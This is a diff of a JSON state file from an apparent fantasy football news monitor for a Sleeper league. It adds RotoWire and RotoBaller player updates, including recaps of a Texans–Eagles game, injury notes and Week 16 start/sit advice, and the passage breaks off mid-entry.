@@ -1,65 +1,37 @@
 {
-  "last_checked_at": "2026-12-25T00:56:54Z",
+  "last_checked_at": "2026-12-25T07:29:22Z",
   "league_id": "1312075409780649984",
   "monitored_player_count": 301,
   "new_story_ids": [
-    "nfl|10219|rotowire|655044|1798147038000",
-    "nfl|10236|rotoballer|231882|1798138816000",
-    "nfl|11292|fantasy_pros|629045|1798151732425",
-    "nfl|11435|rotowire|655060|1798149355000",
-    "nfl|11588|rotoballer|231793|1798070717000",
-    "nfl|11588|rotoballer|231863|1798131042000",
-    "nfl|11588|rotowire|655075|1798152508000",
-    "nfl|11604|rotowire|655063|1798149845000",
-    "nfl|12490|fantasy_pros|629040|1798151732487",
-    "nfl|12490|rotowire|655053|1798148244000",
-    "nfl|12509|rotoballer|231873|1798137014000",
-    "nfl|12512|rotoballer|231875|1798137568000",
-    "nfl|12512|rotowire|655039|1798146461000",
-    "nfl|12529|fantasy_pros|629043|1798151732450",
-    "nfl|13279|fantasy_pros|629028|1798145731917",
-    "nfl|13298|fantasy_pros|629037|1798151732531",
-    "nfl|13301|fantasy_pros|629036|1798151732543",
-    "nfl|13301|rotowire|655043|1798146927000",
-    "nfl|2216|fantasy_pros|629033|1798151132380",
-    "nfl|2216|rotoballer|231868|1798135033000",
-    "nfl|2216|rotowire|655045|1798147195000",
-    "nfl|2449|fantasy_pros|629035|1798151132644",
-    "nfl|2449|rotoballer|231862|1798130640000",
-    "nfl|2449|rotowire|655041|1798146715000",
-    "nfl|4033|rotowire|655050|1798147915000",
-    "nfl|4147|rotoballer|231878|1798138276000",
-    "nfl|4199|fantasy_pros|629047|1798151732766",
-    "nfl|4199|rotoballer|231861|1798129995000",
-    "nfl|4199|rotowire|655035|1798145857000",
-    "nfl|4983|rotoballer|231872|1798136658000",
-    "nfl|4984|rotoballer|231870|1798135812000",
-    "nfl|5844|fantasy_pros|629046|1798151732413",
-    "nfl|5850|rotoballer|231857|1798127213000",
-    "nfl|5872|fantasy_pros|629034|1798151132369",
-    "nfl|5872|rotoballer|231869|1798135632000",
-    "nfl|5872|rotowire|655048|1798147426000",
-    "nfl|6770|rotoballer|231876|1798137881000",
-    "nfl|6801|rotoballer|231880|1798138113000",
-    "nfl|7547|rotowire|655056|1798148638000",
-    "nfl|7564|rotoballer|231883|1798138012000",
-    "nfl|7611|fantasy_pros|629044|1798151732436",
-    "nfl|7611|rotowire|655047|1798147399000",
-    "nfl|7839|rotoballer|231877|1798138394000",
-    "nfl|8134|rotoballer|231874|1798137672000",
-    "nfl|8138|rotoballer|231871|1798136174000",
-    "nfl|8167|rotoballer|231859|1798127594000",
-    "nfl|8205|rotowire|655061|1798149600000",
-    "nfl|9224|rotoballer|231879|1798138271000",
-    "nfl|9501|fantasy_pros|629042|1798151732461",
-    "nfl|9501|rotowire|655046|1798147287000",
-    "nfl|9502|fantasy_pros|629055|1798156532742",
-    "nfl|9502|rotoballer|231884|1798139596000",
-    "nfl|9502|rotowire|655085|1798156362000",
-    "nfl|9504|rotowire|655087|1798156477000",
-    "nfl|9753|fantasy_pros|629029|1798147831954",
-    "nfl|9753|rotoballer|231860|1798129459000",
-    "nfl|9753|rotowire|655038|1798146196000"
+    "nfl|11560|rotoballer|231889|1798154472000",
+    "nfl|11586|rotoballer|231891|1798155071000",
+    "nfl|11604|rotoballer|231912|1798158501000",
+    "nfl|11620|rotoballer|231894|1798155311000",
+    "nfl|11628|rotoballer|231896|1798155194000",
+    "nfl|11628|rotowire|655099|1798177598000",
+    "nfl|12474|rotowire|655091|1798167496000",
+    "nfl|12474|rotowire|655092|1798168851000",
+    "nfl|12474|rotowire|655097|1798176759000",
+    "nfl|12517|rotoballer|231903|1798156572000",
+    "nfl|12519|rotoballer|231892|1798154900000",
+    "nfl|12534|rotoballer|231904|1798157113000",
+    "nfl|12718|rotoballer|231897|1798155574000",
+    "nfl|2020|rotoballer|231909|1798158194000",
+    "nfl|3271|rotoballer|231901|1798156272000",
+    "nfl|3634|rotoballer|231908|1798157711000",
+    "nfl|421|rotoballer|231890|1798154711000",
+    "nfl|5022|rotowire|655103|1798179120000",
+    "nfl|6790|rotoballer|231907|1798156031000",
+    "nfl|6904|rotoballer|231910|1798158072000",
+    "nfl|7042|rotoballer|231885|1798144213000",
+    "nfl|7525|rotoballer|231900|1798156288000",
+    "nfl|7525|rotowire|655095|1798175494000",
+    "nfl|7569|rotoballer|231893|1798155531000",
+    "nfl|7569|rotowire|655094|1798174671000",
+    "nfl|8150|rotoballer|231895|1798155256000",
+    "nfl|9225|rotoballer|231902|1798156613000",
+    "nfl|9225|rotowire|655098|1798177173000",
+    "nfl|9758|rotowire|655096|1798176369000"
   ],
   "schema_version": 1,
   "source": {
@@ -69,6 +41,326 @@
     "provider": "Sleeper"
   },
   "stories": [
+    {
+      "analysis": "Goedert had a reasonably productive return from a three-game absence because of a shoulder injury, tying for second in receptions while also slotting in as the runner-up in receiving yards for the Eagles on the night. Goedert was working with Tanner McKee as his quarterback, as Joe Milton (IR, ankle) is unavailable the rest of the way. As such, the veteran tight end's production may be somewhat capped over the final two games, but Goedert will have some extra time to reestablish his chemistry with McKee before a Week 17 road matchup against the 49ers on Sunday, Jan. 3.",
+      "description": "Goedert secured all three targets for 39 yards in the Eagles' 17-13 loss to the Texans on Thursday.",
+      "metadata": {
+        "analysis": "Goedert had a reasonably productive return from a three-game absence because of a shoulder injury, tying for second in receptions while also slotting in as the runner-up in receiving yards for the Eagles on the night. Goedert was working with Tanner McKee as his quarterback, as Joe Milton (IR, ankle) is unavailable the rest of the way. As such, the veteran tight end's production may be somewhat capped over the final two games, but Goedert will have some extra time to reestablish his chemistry with McKee before a Week 17 road matchup against the 49ers on Sunday, Jan. 3.",
+        "description": "Goedert secured all three targets for 39 yards in the Eagles' 17-13 loss to the Texans on Thursday.",
+        "title": "Dallas Goedert - Three catches in return",
+        "topic_id": "1442072283249123328"
+      },
+      "nfl_team": "PHI",
+      "player_id": "5022",
+      "player_name": "Dallas Goedert",
+      "position": "TE",
+      "published": 1798179120000,
+      "source": "rotowire",
+      "source_key": "655103",
+      "story_id": "nfl|5022|rotowire|655103|1798179120000",
+      "title": "Dallas Goedert - Three catches in return",
+      "url": null
+    },
+    {
+      "analysis": "Harrison's play had been progressively trending upward coming into Thursday, and he proceeded to put together his best all-around game of the season in the narrow win. Harrison led the Texans across the board in receptions, receiving yards and targets on the night, and he capped off his encouraging performance with a 29-yard game-winning contested catch in the back right corner of the end zone with 46 seconds remaining. Harrison now has at least four receptions in five consecutive contests and touchdowns in two straight, affording him plenty of momentum heading into a Week 17 road matchup against the Packers on Monday night, Jan. 4.",
+      "description": "Harrison secured six of eight targets for 66 yards and a touchdown in the Texans' 17-13 win over the Eagles on Thursday.",
+      "metadata": {
+        "analysis": "Harrison's play had been progressively trending upward coming into Thursday, and he proceeded to put together his best all-around game of the season in the narrow win. Harrison led the Texans across the board in receptions, receiving yards and targets on the night, and he capped off his encouraging performance with a 29-yard game-winning contested catch in the back right corner of the end zone with 46 seconds remaining. Harrison now has at least four receptions in five consecutive contests and touchdowns in two straight, affording him plenty of momentum heading into a Week 17 road matchup against the Packers on Monday night, Jan. 4.",
+        "description": "Harrison secured six of eight targets for 66 yards and a touchdown in the Texans' 17-13 win over the Eagles on Thursday.",
+        "title": "Marvin Harrison - Game-winning TD grab Thursday",
+        "topic_id": "1442065990836826112"
+      },
+      "nfl_team": "HOU",
+      "player_id": "11628",
+      "player_name": "Marvin Harrison Jr.",
+      "position": "WR",
+      "published": 1798177598000,
+      "source": "rotowire",
+      "source_key": "655099",
+      "story_id": "nfl|11628|rotowire|655099|1798177598000",
+      "title": "Marvin Harrison - Game-winning TD grab Thursday",
+      "url": null
+    },
+    {
+      "analysis": "With Saquon Barkley (IR, neck) out of the equation, Bigsby and A.J. Dillon handled the Eagles' ground attack Thursday. Bigsby logged two fewer carries than Dillon, but he outgained his backfield mate by 25 rushing yards and was the only one of the two to get into the end zone. Bigsby's rushing touchdown, his second of the season, came on a 19-yard run just before the midway point of the second quarter, and it served as the longest rush of the night for either squad. Bigsby should remain in an expanded role in a Week 17 road matchup against the 49ers on Sunday, Jan. 3.",
+      "description": "Bigsby rushed 12 times for 69 yards and a touchdown and brought in both targets for minus-12 yards in the Eagles' 17-13 loss to the Texans on Thursday.",
+      "metadata": {
+        "analysis": "With Saquon Barkley (IR, neck) out of the equation, Bigsby and A.J. Dillon handled the Eagles' ground attack Thursday. Bigsby logged two fewer carries than Dillon, but he outgained his backfield mate by 25 rushing yards and was the only one of the two to get into the end zone. Bigsby's rushing touchdown, his second of the season, came on a 19-yard run just before the midway point of the second quarter, and it served as the longest rush of the night for either squad. Bigsby should remain in an expanded role in a Week 17 road matchup against the 49ers on Sunday, Jan. 3.",
+        "description": "Bigsby rushed 12 times for 69 yards and a touchdown and brought in both targets for minus-12 yards in the Eagles' 17-13 loss to the Texans on Thursday.",
+        "title": "Tank Bigsby - Efficient performance in expanded role",
+        "topic_id": "1442064733132832768"
+      },
+      "nfl_team": "PHI",
+      "player_id": "9225",
+      "player_name": "Tank Bigsby",
+      "position": "RB",
+      "published": 1798177173000,
+      "source": "rotowire",
+      "source_key": "655098",
+      "story_id": "nfl|9225|rotowire|655098|1798177173000",
+      "title": "Tank Bigsby - Efficient performance in expanded role",
+      "url": null
+    },
+    {
+      "analysis": "Marks exited the game before halftime with an ankle issue that appeared capable of threatening his availability for the rest of the night, but the second-year back returned and was able to contribute 27 second-half rushing yards. Marks led the Texans in rushing yards with a figure that also qualified as his second highest of the season, and with David Montgomery (IR, foot) done for the remainder of the campaign, the former should continue in the lead-back role in a Week 17 road matchup against the Packers on Monday night, Jan. 4.",
+      "description": "Marks rushed 17 times for 68 yards and brought in both targets for 11 yards in the Texans' 17-13 win over the Eagles on Thursday.",
+      "metadata": {
+        "analysis": "Marks exited the game before halftime with an ankle issue that appeared capable of threatening his availability for the rest of the night, but the second-year back returned and was able to contribute 27 second-half rushing yards. Marks led the Texans in rushing yards with a figure that also qualified as his second highest of the season, and with David Montgomery (IR, foot) done for the remainder of the campaign, the former should continue in the lead-back role in a Week 17 road matchup against the Packers on Monday night, Jan. 4.",
+        "description": "Marks rushed 17 times for 68 yards and brought in both targets for 11 yards in the Texans' 17-13 win over the Eagles on Thursday.",
+        "title": "Woody Marks - Navigates ankle issue in win",
+        "topic_id": "1442062215950643200"
+      },
+      "nfl_team": "HOU",
+      "player_id": "12474",
+      "player_name": "Woody Marks",
+      "position": "RB",
+      "published": 1798176759000,
+      "source": "rotowire",
+      "source_key": "655097",
+      "story_id": "nfl|12474|rotowire|655097|1798176759000",
+      "title": "Woody Marks - Navigates ankle issue in win",
+      "url": null
+    },
+    {
+      "analysis": "Despite not taking any sacks while facing a pass defense that had  struggled at times this season, Stroud finished with a season low in passing yards on a night when Tank Dell (abdomen) was inactive but Kayshon Boutte returned from a four-game absence. However, the veteran signal-caller did throw multiple TD passes for the first time in four games, recording impressive scoring strikes to Foster Moreau (16 yards) and Marvin Harrison (29 yards) in the first and fourth quarters, respectively, while rolling right to evade pressure. The latter score proved to be the game winner, and it came after Stroud had tweaked his ankle on the prior possession and had it taped up on the sideline. The late TD affords Stroud some momentum heading into a Week 17 road matchup against the Packers on Monday night, Jan. 4, a game he'll have several extra days to get healthy for.",
+      "description": "Stroud completed 16 of 28 passes for 114 yards with two touchdowns and no interceptions and rushed five times for 15 yards in the Texans' 17-13 win over the Eagles on Thursday.",
+      "metadata": {
+        "analysis": "Despite not taking any sacks while facing a pass defense that had  struggled at times this season, Stroud finished with a season low in passing yards on a night when Tank Dell (abdomen) was inactive but Kayshon Boutte returned from a four-game absence. However, the veteran signal-caller did throw multiple TD passes for the first time in four games, recording impressive scoring strikes to Foster Moreau (16 yards) and Marvin Harrison (29 yards) in the first and fourth quarters, respectively, while rolling right to evade pressure. The latter score proved to be the game winner, and it came after Stroud had tweaked his ankle on the prior possession and had it taped up on the sideline. The late TD affords Stroud some momentum heading into a Week 17 road matchup against the Packers on Monday night, Jan. 4, a game he'll have several extra days to get healthy for.",
+        "description": "Stroud completed 16 of 28 passes for 114 yards with two touchdowns and no interceptions and rushed five times for 15 yards in the Texans' 17-13 win over the Eagles on Thursday.",
+        "title": "C.J. Stroud - Two TD strikes in win",
+        "topic_id": "1442060957273583616"
+      },
+      "nfl_team": "HOU",
+      "player_id": "9758",
+      "player_name": "C.J. Stroud",
+      "position": "QB",
+      "published": 1798176369000,
+      "source": "rotowire",
+      "source_key": "655096",
+      "story_id": "nfl|9758|rotowire|655096|1798176369000",
+      "title": "C.J. Stroud - Two TD strikes in win",
+      "url": null
+    },
+    {
+      "analysis": "Smith led the Eagles in receiving yards and tied for the team lead in targets on a night when Tanner McKee replaced Joe Milton (IR, ankle) under center. Milton threw for only 119 yards and took three sacks, so in that context, Smith's line is much more palatable. The speedy wide receiver is the most explosive playmaker left standing for Philadelphia at this stage of the season following the placement of Saquon Barkley on injured reserve with his neck injury, and Smith will remain McKee's top target in a Week 17 road matchup against the 49ers on Sunday, Jan. 3.",
+      "description": "Smith secured three of seven targets for 44 yards in the Eagles' 17-13 loss to the Texans on Thursday.",
+      "metadata": {
+        "analysis": "Smith led the Eagles in receiving yards and tied for the team lead in targets on a night when Tanner McKee replaced Joe Milton (IR, ankle) under center. Milton threw for only 119 yards and took three sacks, so in that context, Smith's line is much more palatable. The speedy wide receiver is the most explosive playmaker left standing for Philadelphia at this stage of the season following the placement of Saquon Barkley on injured reserve with his neck injury, and Smith will remain McKee's top target in a Week 17 road matchup against the 49ers on Sunday, Jan. 3.",
+        "description": "Smith secured three of seven targets for 44 yards in the Eagles' 17-13 loss to the Texans on Thursday.",
+        "title": "DeVonta Smith - Paces pass catchers in loss",
+        "topic_id": "1442057182077030400"
+      },
+      "nfl_team": "PHI",
+      "player_id": "7525",
+      "player_name": "DeVonta Smith",
+      "position": "WR",
+      "published": 1798175494000,
+      "source": "rotowire",
+      "source_key": "655095",
+      "story_id": "nfl|7525|rotowire|655095|1798175494000",
+      "title": "DeVonta Smith - Paces pass catchers in loss",
+      "url": null
+    },
+    {
+      "analysis": "Collins has had an underwhelming season overall relative to his standards, but Thursday's performance was particularly alarming. The veteran wideout tied/posted his second-lowest reception, receiving yardage and target totals of the campaign, and he went without a touchdown catch for the fifth straight contest. Collins is at 37 receiving yards or less in three of his last four games heading into a Week 17 road matchup against the Packers on Monday night, Jan. 4.",
+      "description": "Collins secured three of five targets for eight yards and rushed once for five yards in the Texans' 17-13 win over the Eagles on Thursday.",
+      "metadata": {
+        "analysis": "Collins has had an underwhelming season overall relative to his standards, but Thursday's performance was particularly alarming. The veteran wideout tied/posted his second-lowest reception, receiving yardage and target totals of the campaign, and he went without a touchdown catch for the fifth straight contest. Collins is at 37 receiving yards or less in three of his last four games heading into a Week 17 road matchup against the Packers on Monday night, Jan. 4.",
+        "description": "Collins secured three of five targets for eight yards and rushed once for five yards in the Texans' 17-13 win over the Eagles on Thursday.",
+        "title": "Nico Collins - Three catches in win",
+        "topic_id": "1442053407555739648"
+      },
+      "nfl_team": "HOU",
+      "player_id": "7569",
+      "player_name": "Nico Collins",
+      "position": "WR",
+      "published": 1798174671000,
+      "source": "rotowire",
+      "source_key": "655094",
+      "story_id": "nfl|7569|rotowire|655094|1798174671000",
+      "title": "Nico Collins - Three catches in win",
+      "url": null
+    },
+    {
+      "analysis": "Marks was seen going to the locker room before halftime and then was considered questionable to return early in the third quarter due to an ankle injury, but he was able to rejoin the Texans offense for the unit's second possession of the second half. He had nine rushes for 41 yards and two catches (on two targets) for 11 yards before his departure.",
+      "description": "Marks (ankle) returned to Thursday's game in Philadelphia, Aaron Wilson of KPRC 2 Houston reports.",
+      "metadata": {
+        "analysis": "Marks was seen going to the locker room before halftime and then was considered questionable to return early in the third quarter due to an ankle injury, but he was able to rejoin the Texans offense for the unit's second possession of the second half. He had nine rushes for 41 yards and two catches (on two targets) for 11 yards before his departure.",
+        "description": "Marks (ankle) returned to Thursday's game in Philadelphia, Aaron Wilson of KPRC 2 Houston reports.",
+        "title": "Woody Marks - Back in Thursday's game",
+        "topic_id": "1442029498080964608"
+      },
+      "nfl_team": "HOU",
+      "player_id": "12474",
+      "player_name": "Woody Marks",
+      "position": "RB",
+      "published": 1798168851000,
+      "source": "rotowire",
+      "source_key": "655092",
+      "story_id": "nfl|12474|rotowire|655092|1798168851000",
+      "title": "Woody Marks - Back in Thursday's game",
+      "url": null
+    },
+    {
+      "analysis": "Marks was seen heading to the locker room before the clock hit 0:00 at the end of the first half, and the Texans deemed him questionable to return at the start of the third quarter. Prior to his exit, he turned nine carries into 41 yards and hauled in both targets for 11 yards. Emari Demercado figures to lead Houston's backfield for as long as Marks is sidelined.",
+      "description": "Marks sustained an ankle injury during Thursday's game at Philadelphia.",
+      "metadata": {
+        "analysis": "Marks was seen heading to the locker room before the clock hit 0:00 at the end of the first half, and the Texans deemed him questionable to return at the start of the third quarter. Prior to his exit, he turned nine carries into 41 yards and hauled in both targets for 11 yards. Emari Demercado figures to lead Houston's backfield for as long as Marks is sidelined.",
+        "description": "Marks sustained an ankle injury during Thursday's game at Philadelphia.",
+        "title": "Woody Marks - Injures ankle in Week 16",
+        "topic_id": "1442024464756768768"
+      },
+      "nfl_team": "HOU",
+      "player_id": "12474",
+      "player_name": "Woody Marks",
+      "position": "RB",
+      "published": 1798167496000,
+      "source": "rotowire",
+      "source_key": "655091",
+      "story_id": "nfl|12474|rotowire|655091|1798167496000",
+      "title": "Woody Marks - Injures ankle in Week 16",
+      "url": null
+    },
+    {
+      "analysis": null,
+      "description": "Las Vegas Raiders tight end Brock Bowers (ankle) was upgraded to a full participant in practice on Thursday, according to Sam Warren of The Athletic. Meanwhile, fellow TE Michael Mayer (knee) missed his second straight practice of the week. Bowers' full practice on Thursday is notable because it was the first time he was listed as a full participant since injuring his ankle on Nov. 15. The 24-year-old Pro Bowler missed two games with his ankle injury and played only 52% of the offensive snaps in his return in the Week 14 loss to the Los Angeles Chargers, when he caught three of seven targets for 55 yards. He handled an 83% snap share in last week's loss to the division-rival Denver Broncos last Sunday and was back to his usual dominant self, catching nine of his 10 targets for 110 yards. It is clear that Bowers is moving further away from his ankle injury, making him a no-doubt, elite TE1 for the Raiders' Week 16 matchup this Sunday versus the visiting Tennessee Titans. And if Mayer is unable to play, which is the way things are trending, the former 13th overall pick from Georgia could see an even more massive target share this weekend. Start Bowers with confidence everywhere.",
+      "metadata": {
+        "description": "Las Vegas Raiders tight end Brock Bowers (ankle) was upgraded to a full participant in practice on Thursday, according to Sam Warren of The Athletic. Meanwhile, fellow TE Michael Mayer (knee) missed his second straight practice of the week. Bowers' full practice on Thursday is notable because it was the first time he was listed as a full participant since injuring his ankle on Nov. 15. The 24-year-old Pro Bowler missed two games with his ankle injury and played only 52% of the offensive snaps in his return in the Week 14 loss to the Los Angeles Chargers, when he caught three of seven targets for 55 yards. He handled an 83% snap share in last week's loss to the division-rival Denver Broncos last Sunday and was back to his usual dominant self, catching nine of his 10 targets for 110 yards. It is clear that Bowers is moving further away from his ankle injury, making him a no-doubt, elite TE1 for the Raiders' Week 16 matchup this Sunday versus the visiting Tennessee Titans. And if Mayer is unable to play, which is the way things are trending, the former 13th overall pick from Georgia could see an even more massive target share this weekend. Start Bowers with confidence everywhere.",
+        "title": "Brock Bowers a Full Participant at Practice on Thursday",
+        "topic_id": "1442063472962605056",
+        "url": "https://www.rotoballer.com/player-news/brock-bowers-full-participant-at-practice-thursday/2030354"
+      },
+      "nfl_team": "LV",
+      "player_id": "11604",
+      "player_name": "Brock Bowers",
+      "position": "TE",
+      "published": 1798158501000,
+      "source": "rotoballer",
+      "source_key": "231912",
+      "story_id": "nfl|11604|rotoballer|231912|1798158501000",
+      "title": "Brock Bowers a Full Participant at Practice on Thursday",
+      "url": "https://www.rotoballer.com/player-news/brock-bowers-full-participant-at-practice-thursday/2030354"
+    },
+    {
+      "analysis": null,
+      "description": "Chicago Bears placekicker Cairo Santos ranks as a fringe top option for the weekend's home meeting with the division-rival Green Bay Packers. The 35-year-old was automatic with his extra-point tries in a loss to the Bills last weekend (4-for-4). However, he'd miss his sixth field goal in 2026 (23-of-29). It's his most missed connections in a season since his second year in the NFL with the Kansas City Chiefs. In fact, Chicago took steps this week to find a replacement for the veteran, hosting two free agents for tryouts. Alas, Santos will enter Week 16's tilt with decent upside in what projects to be an exciting matchup. Friday's bout features a strong 48.5-point over/under. Furthermore, the weather should be mostly clear at Soldier Field, aside from some wind gusts and bitter temperatures. Notably, it appears that another poor performance could be detrimental to Santos' status. Until then, he's a fine redraft play and offers a solid ceiling at his RotoBaller K13 ranking.",
+      "metadata": {
+        "description": "Chicago Bears placekicker Cairo Santos ranks as a fringe top option for the weekend's home meeting with the division-rival Green Bay Packers. The 35-year-old was automatic with his extra-point tries in a loss to the Bills last weekend (4-for-4). However, he'd miss his sixth field goal in 2026 (23-of-29). It's his most missed connections in a season since his second year in the NFL with the Kansas City Chiefs. In fact, Chicago took steps this week to find a replacement for the veteran, hosting two free agents for tryouts. Alas, Santos will enter Week 16's tilt with decent upside in what projects to be an exciting matchup. Friday's bout features a strong 48.5-point over/under. Furthermore, the weather should be mostly clear at Soldier Field, aside from some wind gusts and bitter temperatures. Notably, it appears that another poor performance could be detrimental to Santos' status. Until then, he's a fine redraft play and offers a solid ceiling at his RotoBaller K13 ranking.",
+        "title": "Cairo Santos a Worthy Streamer Against Division Foes",
+        "topic_id": "1442059697615036416",
+        "url": "https://www.rotoballer.com/player-news/cairo-santos-a-worthy-stream-against-division-foes/2030531"
+      },
+      "nfl_team": "CHI",
+      "player_id": "2020",
+      "player_name": "Cairo Santos",
+      "position": "K",
+      "published": 1798158194000,
+      "source": "rotoballer",
+      "source_key": "231909",
+      "story_id": "nfl|2020|rotoballer|231909|1798158194000",
+      "title": "Cairo Santos a Worthy Streamer Against Division Foes",
+      "url": "https://www.rotoballer.com/player-news/cairo-santos-a-worthy-stream-against-division-foes/2030531"
+    },
+    {
+      "analysis": null,
+      "description": "NFL on Prime's James Palmer reports that the most likely scenario is that Jalen Hurts (blood clots) will be the Philadelphia Eagles' starting quarterback in 2027, assuming he has fully recovered from the blood clots that ended his 2026 season prematurely. There are far more questions beyond next season regarding Hurts' contract, which runs through the 2028 season, and what the Eagles' coaching staff might look like. Palmer adds that the Eagles would like to bring QB Joe Milton III (ankle) back as insurance for Hurts next year. Milton, who is scheduled to be a restricted free agent next March, was placed on season-ending Injured Reserve with a high-ankle sprain that he suffered in the Week 15 loss to the Seattle Seahawks last Saturday. The 28-year-old Hurts, a three-time Pro Bowler, could be trade bait in the offseason if he gets back to full health and the Eagles are looking further into the future for more draft picks. He appeared in only five games in 2026 in his seventh year in the NFL and threw for 933 yards, eight touchdowns, and three interceptions. With better health, Hurts still has the dual-threat abilities to bounce back to high-end QB1 status for fantasy managers who roll the dice on him, but he's also much more volatile for fantasy purposes long term with the Eagles' long-term plans a bit up in the air.",
+      "metadata": {
+        "description": "NFL on Prime's James Palmer reports that the most likely scenario is that Jalen Hurts (blood clots) will be the Philadelphia Eagles' starting quarterback in 2027, assuming he has fully recovered from the blood clots that ended his 2026 season prematurely. There are far more questions beyond next season regarding Hurts' contract, which runs through the 2028 season, and what the Eagles' coaching staff might look like. Palmer adds that the Eagles would like to bring QB Joe Milton III (ankle) back as insurance for Hurts next year. Milton, who is scheduled to be a restricted free agent next March, was placed on season-ending Injured Reserve with a high-ankle sprain that he suffered in the Week 15 loss to the Seattle Seahawks last Saturday. The 28-year-old Hurts, a three-time Pro Bowler, could be trade bait in the offseason if he gets back to full health and the Eagles are looking further into the future for more draft picks. He appeared in only five games in 2026 in his seventh year in the NFL and threw for 933 yards, eight touchdowns, and three interceptions. With better health, Hurts still has the dual-threat abilities to bounce back to high-end QB1 status for fantasy managers who roll the dice on him, but he's also much more volatile for fantasy purposes long term with the Eagles' long-term plans a bit up in the air.",
+        "title": "Jalen Hurts Likely to be Eagles' Starting QB in 2027",
+        "topic_id": "1442059697615036417",
+        "url": "https://www.rotoballer.com/player-news/jalen-hurts-likely-to-be-eagles-starting-qb-in-2027/2030528"
+      },
+      "nfl_team": "PHI",
+      "player_id": "6904",
+      "player_name": "Jalen Hurts",
+      "position": "QB",
+      "published": 1798158072000,
+      "source": "rotoballer",
+      "source_key": "231910",
+      "story_id": "nfl|6904|rotoballer|231910|1798158072000",
+      "title": "Jalen Hurts Likely to be Eagles' Starting QB in 2027",
+      "url": "https://www.rotoballer.com/player-news/jalen-hurts-likely-to-be-eagles-starting-qb-in-2027/2030528"
+    },
+    {
+      "analysis": null,
+      "description": "Chicago Bears wide receiver Kalif Raymond remains on the fantasy radar in deeper leagues with a home date against the Green Bay Packers on tap for Week 16. Raymond logged decent output in a Week 15 loss to the Buffalo Bills, hauling in three of six targets for 46 yards. The College of the Holy Cross product has seen a modest uptick over the past two weeks, garnering more than five targets in back-to-back outings for the first time since the first month of the season. Raymond should see less work in the outing with tight end Colston Loveland set to return, though there's still upside for the veteran in a game with a 48.5-point over/under. Raymond doesn't move much in the rankings, but his overall upside is lower with Loveland back in the fold. The former is RotoBaller's PPR WR62 for the divisional clash, and better left on waivers in shallower formats.",
+      "metadata": {
+        "description": "Chicago Bears wide receiver Kalif Raymond remains on the fantasy radar in deeper leagues with a home date against the Green Bay Packers on tap for Week 16. Raymond logged decent output in a Week 15 loss to the Buffalo Bills, hauling in three of six targets for 46 yards. The College of the Holy Cross product has seen a modest uptick over the past two weeks, garnering more than five targets in back-to-back outings for the first time since the first month of the season. Raymond should see less work in the outing with tight end Colston Loveland set to return, though there's still upside for the veteran in a game with a 48.5-point over/under. Raymond doesn't move much in the rankings, but his overall upside is lower with Loveland back in the fold. The former is RotoBaller's PPR WR62 for the divisional clash, and better left on waivers in shallower formats.",
+        "title": "Kalif Raymond a Deep-League Flier in Potential Shootout",
+        "topic_id": "1442058439109914624",
+        "url": "https://www.rotoballer.com/player-news/kalif-raymond-a-deep-league-flyer-in-potential-shootout/2030525"
+      },
+      "nfl_team": "CHI",
+      "player_id": "3634",
+      "player_name": "Kalif Raymond",
+      "position": "WR",
+      "published": 1798157711000,
+      "source": "rotoballer",
+      "source_key": "231908",
+      "story_id": "nfl|3634|rotoballer|231908|1798157711000",
+      "title": "Kalif Raymond a Deep-League Flier in Potential Shootout",
+      "url": "https://www.rotoballer.com/player-news/kalif-raymond-a-deep-league-flyer-in-potential-shootout/2030525"
+    },
+    {
+      "analysis": null,
+      "description": "Chicago Bears running back Kyle Monangai should deliver a solid outing in this weekend's divisional tilt against the visiting Green Bay Packers. Monangai may not be operating at the full extent of his explosiveness due to a toe injury that nagged him most of the campaign. That said, he's been effective and efficient (4.54 yards per carry) as a complementary option in Chicago's attack, and has begun to gain ground on backfield mate D'Andre Swift. The 5-foot-8 second-year pro has matched Swift's carry total in each of the previous two outings in which both were active, and handled a hefty 23-opportunity workload in the latter's stead during a Week 14 win against the Dolphins (82% snap rate). Monangai isn't likely to supersede Swift in the passing game hierarchy, but he will benefit from a Swiss-cheese Packers rush defense this Friday. Green Bay has yielded the sixth-most rushing yards per game this season (129.8), and has conversely been sound against the pass. In light of the plus draw, Monangai stands a good chance to come through on his ranking as RotoBaller's PPR RB35 for Week 16.",
+      "metadata": {
+        "description": "Chicago Bears running back Kyle Monangai should deliver a solid outing in this weekend's divisional tilt against the visiting Green Bay Packers. Monangai may not be operating at the full extent of his explosiveness due to a toe injury that nagged him most of the campaign. That said, he's been effective and efficient (4.54 yards per carry) as a complementary option in Chicago's attack, and has begun to gain ground on backfield mate D'Andre Swift. The 5-foot-8 second-year pro has matched Swift's carry total in each of the previous two outings in which both were active, and handled a hefty 23-opportunity workload in the latter's stead during a Week 14 win against the Dolphins (82% snap rate). Monangai isn't likely to supersede Swift in the passing game hierarchy, but he will benefit from a Swiss-cheese Packers rush defense this Friday. Green Bay has yielded the sixth-most rushing yards per game this season (129.8), and has conversely been sound against the pass. In light of the plus draw, Monangai stands a good chance to come through on his ranking as RotoBaller's PPR RB35 for Week 16.",
+        "title": "Kyle Monangai a Solid Flex in Plus Matchup",
+        "topic_id": "1442055922141663232",
+        "url": "https://www.rotoballer.com/player-news/kyle-monangai-a-solid-flex-in-plus-matchup/2030520"
+      },
+      "nfl_team": "CHI",
+      "player_id": "12534",
+      "player_name": "Kyle Monangai",
+      "position": "RB",
+      "published": 1798157113000,
+      "source": "rotoballer",
+      "source_key": "231904",
+      "story_id": "nfl|12534|rotoballer|231904|1798157113000",
+      "title": "Kyle Monangai a Solid Flex in Plus Matchup",
+      "url": "https://www.rotoballer.com/player-news/kyle-monangai-a-solid-flex-in-plus-matchup/2030520"
+    },
+    {
+      "analysis": null,
+      "description": "Philadelphia Eagles running back Tank Bigsby rushed 12 times for 69 yards and a touchdown and lost 12 yards on his two receptions in his team's Week 16 loss to the Houston Texans on Thursday Night Football. Bigsby was actually out-carried by his backup, running back A.J. Dillon, but easily lapped his teammate efficiency-wise. Bigsby was the lone bright spot on a depressing offense in a miserable low-scoring game, which could lead the team to give him a greater touch share next week. In Week 17, Philadelphia will go on the road to face the San Francisco 49ers, though -- they have an excellent run defense that allows only 3.7 yards per carry to opposing rushers this season. They also hold opposing running backs to the third-fewest fantasy points per game in 2026. Considering this plus the committee backfield touch split from tonight, Bigsby should be firmly off the fantasy radar for Week 17.",
+      "metadata": {
